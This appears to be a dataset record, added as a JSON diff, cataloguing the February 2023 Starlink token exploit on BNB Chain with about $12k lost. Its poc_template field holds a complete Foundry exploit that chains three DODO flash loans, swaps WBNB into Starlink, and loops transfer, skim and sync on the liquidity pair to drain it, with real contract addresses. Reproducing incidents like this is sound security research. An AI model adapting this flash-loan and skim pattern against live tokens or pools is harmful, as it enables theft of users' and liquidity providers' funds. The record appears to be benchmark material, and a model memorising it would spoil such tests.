@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230217_starlink",
+  "slug": "starlink_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "- Starlink",
+  "attack_date": "2023-02-17",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- Starlink - Business Logic Flaw - Lost: ~$12k - Lost: ~$12k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/NumenAlert/status/1626447469361102850\n// https://twitter.com/bbbb/status/1626392605264351235\n// @TX\n// https://bscscan.com/tx/0x146586f05a4513136deab3557ad15df8f77ffbcdbd0dd0724bc66dbeab98a962\n\ncontract ContractTest is Test {\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 Starlink = IERC20(0x518281F34dbf5B76e6cdd3908a6972E8EC49e345);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x425444dA1410940CFdfB6A980Bd16aA7a5376d6D);\n    address dodo1 = 0x0fe261aeE0d1C4DFdDee4102E82Dd425999065F4;\n    address dodo2 = 0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476;\n    address dodo3 = 0xFeAFe253802b77456B4627F8c2306a9CeBb5d681;\n    uint256 dodoFlashAmount1;\n    uint256 dodoFlashAmount2;\n    uint256 dodoFlashAmount3;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 25_729_304);\n    }\n\n    function testExploit() public {\n        dodoFlashAmount1 = WBNB.balanceOf(dodo1);\n        DVM(dodo1).flashLoan(dodoFlashAmount1, 0, address(this), new bytes(1));\n\n        emit log_named_decimal_uint(\"Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        if (msg.sender == dodo1) {\n            dodoFlashAmount2 = WBNB.balanceOf(dodo2);\n            DVM(dodo2).flashLoan(dodoFlashAmount2, 0, address(this), new bytes(1));\n            WBNB.transfer(dodo1, dodoFlashAmount1);\n        } else if (msg.sender == dodo2) {\n            dodoFlashAmount3 = WBNB.balanceOf(dodo3);\n            DVM(dodo3).flashLoan(dodoFlashAmount3, 0, address(this), new bytes(1));\n            WBNB.transfer(dodo2, dodoFlashAmount2);\n        } else if (msg.sender == dodo3) {\n            WBNBToStarlink();\n            while (Starlink.balanceOf(address(Pair)) > 1000) {\n                Starlink.transfer(address(Pair), Starlink.balanceOf(address(Pair)));\n                Pair.skim(address(this));\n                Pair.sync();\n            }\n            StarlinkToWBNB();\n            WBNB.transfer(dodo3, dodoFlashAmount3);\n        }\n    }\n\n    function WBNBToStarlink() internal {\n        uint256 amountIn = WBNB.balanceOf(address(this));\n        WBNB.transfer(address(Pair), WBNB.balanceOf(address(this)));\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(Starlink);\n        uint256[] memory values = Router.getAmountsOut(amountIn, path);\n        values[1] = Starlink.balanceOf(address(Pair)) * 51 / 100;\n        Pair.swap(values[1], 0, address(this), \"\");\n    }\n\n    function StarlinkToWBNB() internal {\n        Starlink.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(Starlink);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            Starlink.balanceOf(address(this)) / 2, 0, path, address(this), block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-02/Starlink_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$12k"
+  }
+}
